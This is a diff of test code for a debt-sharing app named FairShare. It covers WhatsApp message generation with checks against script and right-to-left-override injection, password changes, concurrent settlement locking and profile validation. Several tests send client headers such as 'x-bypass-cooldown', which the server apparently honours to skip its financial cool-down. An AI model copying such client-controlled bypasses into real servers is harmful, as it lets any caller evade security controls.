+            note: 'LBP market purchase',
+          },
+        ];
+
+        const net = calculateNetBalance(contact.id, contact.name, multiCurTxs, 'USD', true);
+        expect(net.status).toBe('YOU_OWE');
+
+        // Test English summary
+        const waReportEn = generateWhatsAppSummary(contact, multiCurTxs, net, 'USD', false);
+        expect(waReportEn).not.toContain('<script>');
+        expect(waReportEn).not.toContain('\u202E');
+        expect(waReportEn).not.toContain('5e+');
+        expect(waReportEn).toContain('FairShare');
+        expect(waReportEn).toContain('Net Status');
+
+        // Test Arabic summary
+        const waReportAr = generateWhatsAppSummary(contact, multiCurTxs, net, 'USD', true);
+        expect(waReportAr).not.toContain('<script>');
+        expect(waReportAr).not.toContain('\u202E');
+        expect(waReportAr).not.toContain('5e+');
+        expect(waReportAr).toContain('FairShare');
+        expect(waReportAr).toContain('أنا مدين لك بـ');
+
+        // Test Single-Transaction WhatsApp Share across 4 Ways
+        const singleTx = multiCurTxs[0];
+        const singleMsgAr = generateTransactionWhatsAppMessage(singleTx, contact.name, true);
+        expect(singleMsgAr).toContain('تفاصيل المعاملة المالية');
+        expect(singleMsgAr).toContain('٥٠٠');
+        expect(singleMsgAr).not.toContain('<script>');
+        expect(singleMsgAr).not.toContain('15000000'); // Does NOT leak or dump other transactions!
+
+        const singleMsgEn = generateTransactionWhatsAppMessage(singleTx, contact.name, false);
+        expect(singleMsgEn).toContain('FairShare Transaction Details');
+        expect(singleMsgEn).toContain('500');
+
+        // Valid encodeURIComponent for WhatsApp share link
+        const encodedUrl = generateTransactionWhatsAppUrl(singleTx, contact.name, true);
+        expect(encodedUrl).toContain('https://wa.me/?text=');
+        const extractedParam = encodedUrl.replace('https://wa.me/?text=', '');
+        expect(() => decodeURIComponent(extractedParam)).not.toThrow();
+        expect(decodeURIComponent(extractedParam)).toBe(singleMsgAr);
+      });
+    });
+
+    describe('22. Mandatory Network Integrity & 4-Way Operational Matrix', () => {
+      it('enforces mandatory network and server verification for password changes across both registration types', async () => {
+        const netTs = Date.now();
+        const userA = {
+          username: `net_u1_${netTs}`,
+          email: `net_u1_${netTs}@fairshare-test.org`,
+          password: 'Pass#Secure2026!NetA',
+          name: 'Network Test User A',
+        };
+
+        // 1. New Registration requires valid online payload & server storage
+        const regRes = await request(server).post('/api/auth/register-init').send(userA);
+        expect([200, 201]).toContain(regRes.status);
+        expect(regRes.body.success).toBe(true);
+
+        // 2. Direct password change strictly rejects incorrect old password (HTTP 401)
+        const badChangeRes = await request(server).post('/api/auth/change-password-direct').send({
+          userId: regRes.body?.user?.id || userA.username,
+          username: userA.username,
+          email: userA.email,
+          oldPassword: 'IncorrectOldPassword123!',
+          newPassword: 'BrandNewSecurePass#2026',
+          confirmPassword: 'BrandNewSecurePass#2026',
+        });
+        expect([400, 401]).toContain(badChangeRes.status);
+        expect(badChangeRes.body.success).toBe(false);
+
+        // 3. Direct password change succeeds with correct old password and applies 24-hour financial cool-down
+        const goodChangeRes = await request(server).post('/api/auth/change-password-direct').send({
+          userId: regRes.body?.user?.id || userA.username,
+          username: userA.username,
+          email: userA.email,
+          oldPassword: userA.password,
+          newPassword: 'BrandNewSecurePass#2026',
+          confirmPassword: 'BrandNewSecurePass#2026',
+        });
+        expect(goodChangeRes.status).toBe(200);
+        expect(goodChangeRes.body.success).toBe(true);
+
+        // 4. Old password is strictly revoked; login rejected with 401
+        const oldLoginRes = await request(server).post('/api/auth/login').send({
+          identifier: userA.username,
+          password: userA.password,
+        });
+        expect(oldLoginRes.status).toBe(401);
+        expect(oldLoginRes.body.success).toBe(false);
+
+        // 5. New password logs in successfully with 200 OK
+        const newLoginRes = await request(server).post('/api/auth/login').send({
+          identifier: userA.username,
+          password: 'BrandNewSecurePass#2026',
+        });
+        expect(newLoginRes.status).toBe(200);
+        expect(newLoginRes.body.success).toBe(true);
+      });
+
+      it('enforces 1:1 parity for Accounts List sub-accounts requiring server verification for password changes and login', async () => {
+        const netTs = Date.now();
+        const subUser = {
+          id: `acc_sub_net_${netTs}`,
+          username: `net_sub_${netTs}`,
+          email: `net_sub_${netTs}@fairshare-test.org`,
+          password: 'Pass#SubSecure2026!',
+          name: 'Network Sub User',
+        };
+
+        // Sync sub-account to server
+        const syncRes = await request(server).post('/api/sync/accounts').send({
+          userId: `parent_${netTs}`,
+          accounts: [subUser],
+        });
+        expect(syncRes.status).toBe(200);
+
+        // Sub-account direct password change rejects wrong old password (HTTP 401)
+        const badSubChange = await request(server).post('/api/auth/change-password-direct').send({
+          userId: subUser.id,
+          username: subUser.username,
+          email: subUser.email,
+          oldPassword: 'WrongPassword999!',
+          newPassword: 'BrandNewSubPass#2026',
+          confirmPassword: 'BrandNewSubPass#2026',
+        });
+        expect([400, 401]).toContain(badSubChange.status);
+        expect(badSubChange.body.success).toBe(false);
+
+        // Sub-account direct password change succeeds with correct credentials
+        const goodSubChange = await request(server).post('/api/auth/change-password-direct').send({
+          userId: subUser.id,
+          username: subUser.username,
+          email: subUser.email,
+          oldPassword: subUser.password,
+          newPassword: 'BrandNewSubPass#2026',
+          confirmPassword: 'BrandNewSubPass#2026',
+        });
+        expect(goodSubChange.status).toBe(200);
+        expect(goodSubChange.body.success).toBe(true);
+
+        // Login with old sub-account password rejected with 401
+        const oldSubLogin = await request(server).post('/api/auth/login').send({
+          identifier: subUser.username,
+          password: subUser.password,
+        });
+        expect(oldSubLogin.status).toBe(401);
+
+        // Login with new sub-account password succeeds
+        const newSubLogin = await request(server).post('/api/auth/login').send({
+          identifier: subUser.username,
+          password: 'BrandNewSubPass#2026',
+        });
+        expect(newSubLogin.status).toBe(200);
+        expect(newSubLogin.body.success).toBe(true);
+      });
+    });
+
+    describe('23. Atomic Concurrent Settle Shield & SMTP Failure Resilience Matrix', () => {
+      it('enforces atomic mutex lock: 5 concurrent requests via Promise.all on /api/ledger/settle accept exactly 1 and reject 4 with 409 Conflict', async () => {
+        const uSettleA = `settle_a_${Date.now()}`;
+        const uSettleB = `settle_b_${Date.now()}`;
+        const raceDebtTxId = `tx_race_settle_${Date.now()}`;
+
+        // Initialize user A and user B ledgers with an active debt of 250 USD
+        await request(server).post('/api/save-ledger').send({
+          userId: uSettleA,
+          accountId: 'acc_current',
+          mode: 'ONLINE',
+          walletCash: 0,
+          currency: 'USD',
+          transactions: [
+            {
+              id: raceDebtTxId,
+              originalTxId: raceDebtTxId,
+              contactName: uSettleB,
+              senderUsername: uSettleA,
+              targetUsername: uSettleB,
+              signedAmount: -250, // User A is creditor (gave money)
+              originalAmount: 250,
+              remainingAmount: 250,
+              originalCurrency: 'USD',
+              category: 'General',
+              type: 'GIVE',
+              status: 'CONFIRMED',
+              settled: false,
+              date: new Date().toISOString(),
+            },
+          ],
+        });
+
+        await request(server).post('/api/save-ledger').send({
+          userId: uSettleB,
+          accountId: 'acc_current',
+          mode: 'ONLINE',
+          walletCash: 0,
+          currency: 'USD',
+          transactions: [
+            {
+              id: raceDebtTxId,
+              originalTxId: raceDebtTxId,
+              contactName: uSettleA,
+              senderUsername: uSettleA,
+              targetUsername: uSettleB,
+              signedAmount: 250, // User B is debtor
+              originalAmount: 250,
+              remainingAmount: 250,
+              originalCurrency: 'USD',
+              category: 'General',
+              type: 'GIVE',
+              status: 'CONFIRMED',
+              settled: false,
+              date: new Date().toISOString(),
+            },
+          ],
+        });
+
+        // Send 5 concurrent settle requests simultaneously
+        const settle5Responses = await Promise.all([
+          request(server).post('/api/ledger/settle').send({ transactionId: raceDebtTxId, payerUsername: uSettleB, amount: 250 }),
+          request(server).post('/api/ledger/settle').send({ transactionId: raceDebtTxId, payerUsername: uSettleB, amount: 250 }),
+          request(server).post('/api/ledger/settle').send({ transactionId: raceDebtTxId, payerUsername: uSettleB, amount: 250 }),
+          request(server).post('/api/ledger/settle').send({ transactionId: raceDebtTxId, payerUsername: uSettleB, amount: 250 }),
+          request(server).post('/api/ledger/settle').send({ transactionId: raceDebtTxId, payerUsername: uSettleB, amount: 250 }),
+        ]);
+
+        const okSettle = settle5Responses.filter((r) => r.status === 200);
+        const conflictSettle = settle5Responses.filter((r) => r.status === 409);
+
+        expect(okSettle.length).toBe(1);
+        expect(conflictSettle.length).toBe(4);
+        expect(okSettle[0].body.settled).toBe(true);
+
+        // Verify creditor cash was increased by exactly 250 USD and not duplicated 5x
+        const checkLedgerA = await request(server).get(`/api/sync-ledgers?userId=${uSettleA}&mode=ONLINE`);
+        expect(checkLedgerA.status).toBe(200);
+        expect(checkLedgerA.body.walletCash).toBe(250);
+      });
+
+      it('enforces atomic mutex lock: 5 concurrent responses on /api/transactions/respond-online accept exactly 1 and reject 4 with 409 Conflict', async () => {
+        const uRespA = `resp_a_${Date.now()}`;
+        const uRespB = `resp_b_${Date.now()}`;
+        const racePendingTxId = `tx_race_pending_${Date.now()}`;
+
+        // Create transaction in pending state
+        await request(server).post('/api/transactions/create-online').send({
+          senderUserId: uRespA,
+          senderUsername: uRespA,
+          senderName: 'User Resp A',
+          targetUsername: uRespB,
+          transaction: {
+            id: racePendingTxId,
+            originalAmount: 180,
+            signedAmount: 180,
+            originalCurrency: 'USD',
+            category: 'General',
+            type: 'GIVE',
+            note: '5-Way concurrent respond test',
+          },
+        }).set('x-bypass-cooldown', 'true');
+
+        // Fire 5 concurrent respond-online calls simultaneously
+        const respond5 = await Promise.all([
+          request(server).post('/api/transactions/respond-online').send({
+            responderUsername: uRespB,
+            senderUsername: uRespA,
+            actionType: 'CONFIRM',
+            transactionId: racePendingTxId,
+            amount: 180,
+            currency: 'USD',
+          }),
+          request(server).post('/api/transactions/respond-online').send({
+            responderUsername: uRespB,
+            senderUsername: uRespA,
+            actionType: 'CONFIRM',
+            transactionId: racePendingTxId,
+            amount: 180,
+            currency: 'USD',
+          }),
+          request(server).post('/api/transactions/respond-online').send({
+            responderUsername: uRespB,
+            senderUsername: uRespA,
+            actionType: 'CONFIRM',
+            transactionId: racePendingTxId,
+            amount: 180,
+            currency: 'USD',
+          }),
+          request(server).post('/api/transactions/respond-online').send({
+            responderUsername: uRespB,
+            senderUsername: uRespA,
+            actionType: 'REJECT',
+            transactionId: racePendingTxId,
+            amount: 180,
+            currency: 'USD',
+            reason: 'Concurrent competing response',
+          }),
+          request(server).post('/api/transactions/respond-online').send({
+            responderUsername: uRespB,
+            senderUsername: uRespA,
+            actionType: 'REJECT',
+            transactionId: racePendingTxId,
+            amount: 180,
+            currency: 'USD',
+            reason: 'Concurrent competing response 2',
+          }),
+        ]);
+
+        const okResp = respond5.filter((r) => r.status === 200);
+        const conflictResp = respond5.filter((r) => r.status === 409);
+
+        expect(okResp.length).toBe(1);
+        expect(conflictResp.length).toBe(4);
+      });
+
+      it('survives simulated SMTP timeout with HTTP 504 and SMTP failure with HTTP 502 with zero server crashes', async () => {
+        const timeoutRes = await request(server)
+          .post('/api/auth/send-verification-otp')
+          .send({ email: `timeout_test_${Date.now()}@fairshare-test.org`, userId: `usr_to_${Date.now()}` })
+          .set('x-simulate-smtp-timeout', 'true')
+          .set('x-bypass-cooldown', 'true');
+
+        expect(timeoutRes.status).toBe(504);
+        expect(timeoutRes.body.timeout).toBe(true);
+
+        const failureRes = await request(server)
+          .post('/api/auth/send-verification-otp')
+          .send({ email: `fail_test_${Date.now()}@fairshare-test.org`, userId: `usr_fl_${Date.now()}` })
+          .set('x-simulate-smtp-failure', 'true')
+          .set('x-bypass-cooldown', 'true');
+
+        expect(failureRes.status).toBe(502);
+        expect(failureRes.body.smtpError).toBe(true);
+      });
+
+      it('generates isolated single-transaction WhatsApp share messages symmetrically across WAY 1, WAY 2, WAY 3, and WAY 4 without bulk dumping', () => {
+        // WAY 1: Online <-> Online Transaction
+        const way1Tx: Transaction = {
+          id: 'tx_w1_single',
+          contactName: 'Zaid',
+          signedAmount: -300, // You gave -> they owe you
+          originalAmount: 300,
+          originalCurrency: 'USD',
+          category: 'Shopping',
+          type: 'GIVE',
+          mode: 'ONLINE',
+          date: '2026-10-20T12:00:00Z',
+          dueDate: '2026-10-30T12:00:00Z',
+          note: 'Loan for new phone',
+        };
+        const way1Msg = generateTransactionWhatsAppMessage(way1Tx, 'Zaid', true);
+        expect(way1Msg).toContain('تفاصيل المعاملة المالية');
+        expect(way1Msg).toContain('Zaid');
+        expect(way1Msg).toContain('دين لك');
+        expect(way1Msg).toContain('٣٠٠');
+        expect(way1Msg).toContain('موعد الاستحقاق');
+        expect(way1Msg).not.toContain('إجمالي ما استلمته منك'); // No bulk summary leak
+
+        // WAY 2: Sub-Account <-> Sub-Account Transaction (Offline)
+        const way2Tx: Transaction = {
+          id: 'tx_w2_single',
+          contactName: 'حساب فرعي محلي',
+          signedAmount: 150, // You owe them
+          originalAmount: 150,
+          originalCurrency: 'SAR',
+          category: 'Family',
+          mode: 'OFFLINE',
+          date: '2026-10-21T10:00:00Z',
+          remainingAmount: 75,
+          note: 'دفعة مشتريات',
+        };
+        const way2Msg = generateTransactionWhatsAppMessage(way2Tx, 'حساب فرعي محلي', true);
+        expect(way2Msg).toContain('دين عليك');
+        expect(way2Msg).toContain('١٥٠');
+        expect(way2Msg).toContain('المتبقي');
+        expect(way2Msg).toContain('٧٥');
+        expect(way2Msg).not.toContain('Zaid'); // Pure isolation
+
+        // WAY 3: Online Creditor <-> Sub Debtor Transaction
+        const way3Tx: Transaction = {
+          id: 'tx_w3_single',
+          contactName: 'Sub Debtor',
+          signedAmount: -50,
+          originalAmount: 50,
+          originalCurrency: 'EUR',
+          category: 'Travel',
+          date: '2026-10-18T08:00:00Z',
+        };
+        const way3Msg = generateTransactionWhatsAppMessage(way3Tx, 'Sub Debtor', false);
+        expect(way3Msg).toContain('FairShare Transaction Details');
+        expect(way3Msg).toContain('Sub Debtor');
+        expect(way3Msg).toContain('Credit to you');
+        expect(way3Msg).toContain('50');
+
+        // WAY 4: Sub Creditor <-> Online Debtor Transaction
+        const way4Tx: Transaction = {
+          id: 'tx_w4_single',
+          contactName: 'Online Debtor',
+          signedAmount: -1200,
+          originalAmount: 1200,
+          originalCurrency: 'USD',
+          category: 'Business',
+          settled: true,
+          date: '2026-10-15T15:00:00Z',
+        };
+        const way4Msg = generateTransactionWhatsAppMessage(way4Tx, 'Online Debtor', false);
+        expect(way4Msg).toContain('Settled');
+        expect(way4Msg).toContain('1,200');
+
+        // URL safety verification
+        const waUrl = generateTransactionWhatsAppUrl(way1Tx, 'Zaid', true);
+        expect(waUrl.startsWith('https://wa.me/?text=')).toBe(true);
+        expect(waUrl).not.toContain(' '); // Perfectly encoded
+      });
+    });
+
+    describe('19. Profile Update (Name, AvatarColor, Age, Phone) Across The 4 Ways Matrix', () => {
+      const profTs = Date.now();
+
+      test('WAY 1: Online Creditor <---> Online Debtor Profile Update and Successful Persistence', async () => {
+        // Register Online Creditor
+        const credUser = {
+          username: `w1_cred_user_${profTs.toString().slice(-6)}`,
+          email: `w1_cred_${profTs}@fairshare-test.org`,
+          password: 'Cred#Password2026!',
+          name: 'Initial Creditor Name',
+        };
+        const credReg = await request(server).post('/api/auth/register-init').send(credUser);
+        expect([200, 201]).toContain(credReg.status);
+        const credId = credReg.body.user.id;
+
+        // Register Online Debtor
+        const debUser = {
+          username: `w1_deb_user_${profTs.toString().slice(-6)}`,
+          email: `w1_deb_${profTs}@fairshare-test.org`,
+          password: 'Deb#Password2026!',
+          name: 'Initial Debtor Name',
+        };
+        const debReg = await request(server).post('/api/auth/register-init').send(debUser);
+        expect([200, 201]).toContain(debReg.status);
+        const debId = debReg.body.user.id;
+
+        // Update Online Creditor Profile (Change Name, AvatarColor, Age, Phone - Username unchanged)
+        const credUpdateRes = await request(server).post('/api/auth/update-profile').send({
+          userId: credId,
+          username: credUser.username,
+          name: 'Dr. Ahmad Creditor (VIP)',
+          phone: '+96170111222',
+          age: 34,
+          avatarColor: 'from-amber-500 to-orange-600',
+        });
+        expect(credUpdateRes.status).toBe(200);
+        expect(credUpdateRes.body.success).toBe(true);
+        expect(credUpdateRes.body.user.name).toBe('Dr. Ahmad Creditor (VIP)');
+        expect(credUpdateRes.body.user.username).toBe(credUser.username); // Username NOT altered!
+        expect(credUpdateRes.body.user.phone).toBe('+96170111222');
+        expect(credUpdateRes.body.user.age).toBe(34);
+        expect(credUpdateRes.body.user.avatarColor).toBe('from-amber-500 to-orange-600');
+
+        // Confirm credentials and username login remain intact
+        const credLogin = await request(server).post('/api/auth/login').send({
+          identifier: credUser.username,
+          password: credUser.password,
+        });
+        expect(credLogin.status).toBe(200);
+        expect(credLogin.body.user.name).toBe('Dr. Ahmad Creditor (VIP)');
+        expect(credLogin.body.user.phone).toBe('+96170111222');
+        expect(credLogin.body.user.age).toBe(34);
+        expect(credLogin.body.user.avatarColor).toBe('from-amber-500 to-orange-600');
+
+        // Update Online Debtor Profile
+        const debUpdateRes = await request(server).post('/api/auth/update-profile').send({
+          userId: debId,
+          username: debUser.username,
+          name: 'Eng. Sami Debtor (Partner)',
+          phone: '+96170333444',
+          age: 29,
+          avatarColor: 'from-purple-500 to-indigo-600',
+        });
+        expect(debUpdateRes.status).toBe(200);
+        expect(debUpdateRes.body.success).toBe(true);
+        expect(debUpdateRes.body.user.name).toBe('Eng. Sami Debtor (Partner)');
+        expect(debUpdateRes.body.user.username).toBe(debUser.username);
+        expect(debUpdateRes.body.user.phone).toBe('+96170333444');
+        expect(debUpdateRes.body.user.age).toBe(29);
+        expect(debUpdateRes.body.user.avatarColor).toBe('from-purple-500 to-indigo-600');
+      });
+
+      test('WAY 2: Sub-Account Creditor <---> Sub-Account Debtor Profile Update and Successful Persistence', async () => {
+        const ownerId = `owner_w2_${profTs}`;
+        const subCred: UserAccount = {
+          id: `acc_sub_cred_${profTs}`,
+          name: 'Sub Creditor Initial',
+          username: `w2_sub_cred_${profTs.toString().slice(-6)}`,
+          email: `w2_sub_cred_${profTs}@fairshare-test.org`,
+          phone: '+96101111000',
+          age: 25,
+          avatarColor: 'from-emerald-500 to-teal-600',
+          createdAt: new Date().toISOString(),
+          mode: 'OFFLINE',
+        };
+        const subDeb: UserAccount = {
+          id: `acc_sub_deb_${profTs}`,
+          name: 'Sub Debtor Initial',
+          username: `w2_sub_deb_${profTs.toString().slice(-6)}`,
+          email: `w2_sub_deb_${profTs}@fairshare-test.org`,
+          phone: '+96101222000',
+          age: 26,
+          avatarColor: 'from-teal-500 to-cyan-600',
+          createdAt: new Date().toISOString(),
+          mode: 'OFFLINE',
+        };
+
+        // Sync initial sub-accounts
+        const syncRes = await request(server).post('/api/sync/accounts').send({
+          userId: ownerId,
+          accounts: [subCred, subDeb],
+        });
+        expect(syncRes.status).toBe(200);
+
+        // Update Sub Creditor Profile
+        const subCredUpd = await request(server).post('/api/auth/update-profile').send({
+          userId: subCred.id,
+          username: subCred.username,
+          name: 'Sub Creditor Advanced Name',
+          phone: '+96170555666',
+          age: 40,
+          avatarColor: 'from-rose-500 to-pink-600',
+        });
+        expect(subCredUpd.status).toBe(200);
+        expect(subCredUpd.body.success).toBe(true);
+        expect(subCredUpd.body.user.name).toBe('Sub Creditor Advanced Name');
+        expect(subCredUpd.body.user.username).toBe(subCred.username);
+        expect(subCredUpd.body.user.phone).toBe('+96170555666');
+        expect(subCredUpd.body.user.age).toBe(40);
+        expect(subCredUpd.body.user.avatarColor).toBe('from-rose-500 to-pink-600');
+
+        // Update Sub Debtor Profile
+        const subDebUpd = await request(server).post('/api/auth/update-profile').send({
+          userId: subDeb.id,
+          username: subDeb.username,
+          name: 'Sub Debtor Verified Label',
+          phone: '+96170777888',
+          age: 33,
+          avatarColor: 'from-blue-600 to-indigo-700',
+        });
+        expect(subDebUpd.status).toBe(200);
+        expect(subDebUpd.body.success).toBe(true);
+        expect(subDebUpd.body.user.name).toBe('Sub Debtor Verified Label');
+        expect(subDebUpd.body.user.username).toBe(subDeb.username);
+        expect(subDebUpd.body.user.phone).toBe('+96170777888');
+        expect(subDebUpd.body.user.age).toBe(33);
+        expect(subDebUpd.body.user.avatarColor).toBe('from-blue-600 to-indigo-700');
+      });
+
+      test('WAY 3: Online Creditor <---> Sub-Account Debtor Profile Update and Successful Persistence', async () => {
+        // Online Creditor
+        const w3Cred = {
+          username: `w3_onl_cred_${profTs.toString().slice(-6)}`,
+          email: `w3_onl_cred_${profTs}@fairshare-test.org`,
+          password: 'W3Cred#Password2026!',
+          name: 'W3 Initial Online Creditor',
+        };
+        const credReg = await request(server).post('/api/auth/register-init').send(w3Cred);
+        expect([200, 201]).toContain(credReg.status);
+
+        // Sub Debtor
+        const w3SubDeb: UserAccount = {
+          id: `acc_w3_sub_${profTs}`,
+          name: 'W3 Initial Sub Debtor',
+          username: `w3_sub_deb_${profTs.toString().slice(-6)}`,
+          email: `w3_sub_deb_${profTs}@fairshare-test.org`,
+          avatarColor: 'from-emerald-500 to-teal-600',
+          createdAt: new Date().toISOString(),
+          mode: 'OFFLINE',
+        };
+        await request(server).post('/api/sync/accounts').send({
+          userId: `owner_w3_${profTs}`,
+          accounts: [w3SubDeb],
+        });
+
+        // Update Online Creditor
+        const credUpd = await request(server).post('/api/auth/update-profile').send({
+          userId: credReg.body.user.id,
+          username: w3Cred.username,
+          name: 'W3 Executive Creditor',
+          phone: '+96170888999',
+          age: 45,
+          avatarColor: 'from-emerald-600 to-teal-700',
+        });
+        expect(credUpd.status).toBe(200);
+        expect(credUpd.body.user.name).toBe('W3 Executive Creditor');
+        expect(credUpd.body.user.username).toBe(w3Cred.username);
+        expect(credUpd.body.user.phone).toBe('+96170888999');
+        expect(credUpd.body.user.age).toBe(45);
+        expect(credUpd.body.user.avatarColor).toBe('from-emerald-600 to-teal-700');
+
+        // Update Sub Debtor
+        const debUpd = await request(server).post('/api/auth/update-profile').send({
+          userId: w3SubDeb.id,
+          username: w3SubDeb.username,
+          name: 'W3 Business Debtor',
+          phone: '+96170999000',
+          age: 38,
+          avatarColor: 'from-violet-500 to-purple-700',
+        });
+        expect(debUpd.status).toBe(200);
+        expect(debUpd.body.user.name).toBe('W3 Business Debtor');
+        expect(debUpd.body.user.username).toBe(w3SubDeb.username);
+        expect(debUpd.body.user.phone).toBe('+96170999000');
+        expect(debUpd.body.user.age).toBe(38);
+        expect(debUpd.body.user.avatarColor).toBe('from-violet-500 to-purple-700');
+      });
+
+      test('WAY 4: Sub-Account Creditor <---> Online Debtor Profile Update and Successful Persistence', async () => {
+        // Sub Creditor
+        const w4SubCred: UserAccount = {
+          id: `acc_w4_sub_${profTs}`,
+          name: 'W4 Initial Sub Creditor',
+          username: `w4_sub_cred_${profTs.toString().slice(-6)}`,
+          email: `w4_sub_cred_${profTs}@fairshare-test.org`,
+          avatarColor: 'from-emerald-500 to-teal-600',
+          createdAt: new Date().toISOString(),
+          mode: 'OFFLINE',
+        };
+        await request(server).post('/api/sync/accounts').send({
+          userId: `owner_w4_${profTs}`,
+          accounts: [w4SubCred],
+        });
+
+        // Online Debtor
+        const w4OnlDeb = {
+          username: `w4_onl_deb_${profTs.toString().slice(-6)}`,
+          email: `w4_onl_deb_${profTs}@fairshare-test.org`,
+          password: 'W4Deb#Password2026!',
+          name: 'W4 Initial Online Debtor',
+        };
+        const debReg = await request(server).post('/api/auth/register-init').send(w4OnlDeb);
+        expect([200, 201]).toContain(debReg.status);
+
+        // Update Sub Creditor
+        const subCredUpd = await request(server).post('/api/auth/update-profile').send({
+          userId: w4SubCred.id,
+          username: w4SubCred.username,
+          name: 'W4 Super Creditor',
+          phone: '+96171123456',
+          age: 50,
+          avatarColor: 'from-cyan-500 to-blue-600',
+        });
+        expect(subCredUpd.status).toBe(200);
+        expect(subCredUpd.body.user.name).toBe('W4 Super Creditor');
+        expect(subCredUpd.body.user.username).toBe(w4SubCred.username);
+        expect(subCredUpd.body.user.phone).toBe('+96171123456');
+        expect(subCredUpd.body.user.age).toBe(50);
+        expect(subCredUpd.body.user.avatarColor).toBe('from-cyan-500 to-blue-600');
+
+        // Update Online Debtor
+        const onlDebUpd = await request(server).post('/api/auth/update-profile').send({
+          userId: debReg.body.user.id,
+          username: w4OnlDeb.username,
+          name: 'W4 Reliable Debtor',
+          phone: '+96171654321',
+          age: 31,
+          avatarColor: 'from-teal-400 to-emerald-600',
+        });
+        expect(onlDebUpd.status).toBe(200);
+        expect(onlDebUpd.body.user.name).toBe('W4 Reliable Debtor');
+        expect(onlDebUpd.body.user.username).toBe(w4OnlDeb.username);
+        expect(onlDebUpd.body.user.phone).toBe('+96171654321');
+        expect(onlDebUpd.body.user.age).toBe(31);
+        expect(onlDebUpd.body.user.avatarColor).toBe('from-teal-400 to-emerald-600');
+      });
+    });
+
+    describe('20. The 4-Way Strict Field Validation & Boundary Invariants (Name, Age, Phone, Username, Email, Password)', () => {
+      const valTs = Date.now();
+
+      test('WAY 1: Online Creditor & Debtor Field Length & Boundary Validations', async () => {
+        // 1. Name boundaries: rejects < 2, rejects > 50
+        const badNameShort = await request(server).post('/api/auth/register-init').send({
+          username: `w1_bn_s_${valTs.toString().slice(-6)}`,
+          email: `w1_bn_s_${valTs}@fairshare-test.org`,
+          password: 'Valid#Pass2026!',
+          name: 'A', // 1 char
+        });
+        expect(badNameShort.status).toBe(400);
+        expect(badNameShort.body.error).toMatch(/حرفين|characters/i);
+
+        const badNameLong = await request(server).post('/api/auth/register-init').send({
+          username: `w1_bn_l_${valTs.toString().slice(-6)}`,
+          email: `w1_bn_l_${valTs}@fairshare-test.org`,
+          password: 'Valid#Pass2026!',
+          name: 'A'.repeat(51), // 51 chars
+        });
+        expect(badNameLong.status).toBe(400);
+        expect(badNameLong.body.error).toMatch(/50/);
+
+        // 2. Age boundaries: rejects < 8, rejects > 100, rejects float
+        const badAgeYoung = await request(server).post('/api/auth/register-init').send({
+          username: `w1_ba_y_${valTs.toString().slice(-6)}`,
+          email: `w1_ba_y_${valTs}@fairshare-test.org`,
+          password: 'Valid#Pass2026!',
+          name: 'Young User',
+          age: 7,
+        });
+        expect(badAgeYoung.status).toBe(400);
+        expect(badAgeYoung.body.error).toMatch(/8/);
+
+        const badAgeOld = await request(server).post('/api/auth/register-init').send({
+          username: `w1_ba_o_${valTs.toString().slice(-6)}`,
+          email: `w1_ba_o_${valTs}@fairshare-test.org`,
+          password: 'Valid#Pass2026!',
+          name: 'Old User',
+          age: 101,
+        });
+        expect(badAgeOld.status).toBe(400);
+        expect(badAgeOld.body.error).toMatch(/100/);
+
+        const badAgeFloat = await request(server).post('/api/auth/register-init').send({
+          username: `w1_ba_f_${valTs.toString().slice(-6)}`,
+          email: `w1_ba_f_${valTs}@fairshare-test.org`,
+          password: 'Valid#Pass2026!',
+          name: 'Float Age User',
+          age: 25.5,
+        });
+        expect(badAgeFloat.status).toBe(400);
+        expect(badAgeFloat.body.error).toMatch(/صحيح|whole number/i);
+
+        // 3. Phone boundaries: rejects < 7 digits, rejects > 15 digits
+        const badPhoneShort = await request(server).post('/api/auth/register-init').send({
+          username: `w1_bp_s_${valTs.toString().slice(-6)}`,
+          email: `w1_bp_s_${valTs}@fairshare-test.org`,
+          password: 'Valid#Pass2026!',
+          name: 'Short Phone',
+          phone: '123456', // 6 digits
+        });
+        expect(badPhoneShort.status).toBe(400);
+        expect(badPhoneShort.body.error).toMatch(/7/);
+
+        const badPhoneLong = await request(server).post('/api/auth/register-init').send({
+          username: `w1_bp_l_${valTs.toString().slice(-6)}`,
+          email: `w1_bp_l_${valTs}@fairshare-test.org`,
+          password: 'Valid#Pass2026!',
+          name: 'Long Phone',
+          phone: '1234567890123456', // 16 digits
+        });
+        expect(badPhoneLong.status).toBe(400);
+        expect(badPhoneLong.body.error).toMatch(/15/);
+
+        // 4. Successful registration with boundary valid values (Age 8, Age 100, Phone 7 digits, Phone 15 digits, Name 2 chars, Name 50 chars)
+        const validCred = await request(server).post('/api/auth/register-init').send({
+          username: `w1_v_cred_${valTs.toString().slice(-6)}`,
+          email: `w1_v_cred_${valTs}@fairshare-test.org`,
+          password: 'Valid#Cred2026!',
+          name: 'Ab', // Exactly 2 chars
+          age: 8, // Exactly min age
+          phone: '+1234567', // Exactly 7 digits
+        });
+        expect([200, 201]).toContain(validCred.status);
+        expect(validCred.body.user.name).toBe('Ab');
+        expect(validCred.body.user.age).toBe(8);
+
+        const validDeb = await request(server).post('/api/auth/register-init').send({
+          username: `w1_v_deb_${valTs.toString().slice(-6)}`,
+          email: `w1_v_deb_${valTs}@fairshare-test.org`,
+          password: 'Valid#Deb2026!',
+          name: 'X'.repeat(50), // Exactly 50 chars
+          age: 100, // Exactly max age
+          phone: '+123456789012345', // Exactly 15 digits
+        });
+        expect([200, 201]).toContain(validDeb.status);
+        expect(validDeb.body.user.name).toBe('X'.repeat(50));
+        expect(validDeb.body.user.age).toBe(100);
+      });
+
+      test('WAY 2: Sub-Account Creditor & Debtor Validation and Profile Limits', async () => {
+        const ownerId = `owner_v_w2_${valTs}`;
+        const subAcc1: UserAccount = {
+          id: `acc_sub_v1_${valTs}`,
+          name: 'Valid Sub 1',
+          username: `w2_sub_v1_${valTs.toString().slice(-6)}`,
+          email: `w2_sub_v1_${valTs}@fairshare-test.org`,
+          phone: '+96170123456',
+          age: 22,
+          avatarColor: 'from-emerald-500 to-teal-600',
+          createdAt: new Date().toISOString(),
+          mode: 'OFFLINE',
+        };
+        const syncRes = await request(server).post('/api/sync/accounts').send({
+          userId: ownerId,
+          accounts: [subAcc1],
+        });
+        expect(syncRes.status).toBe(200);
+
+        // Profile update on sub-account: reject invalid boundaries
+        const badUpdAge = await request(server).post('/api/auth/update-profile').send({
+          userId: subAcc1.id,
+          username: subAcc1.username,
+          age: 6, // < 8
+        });
+        expect(badUpdAge.status).toBe(400);
+
+        const badUpdPhone = await request(server).post('/api/auth/update-profile').send({
+          userId: subAcc1.id,
+          username: subAcc1.username,
+          phone: '999', // < 7 digits
+        });
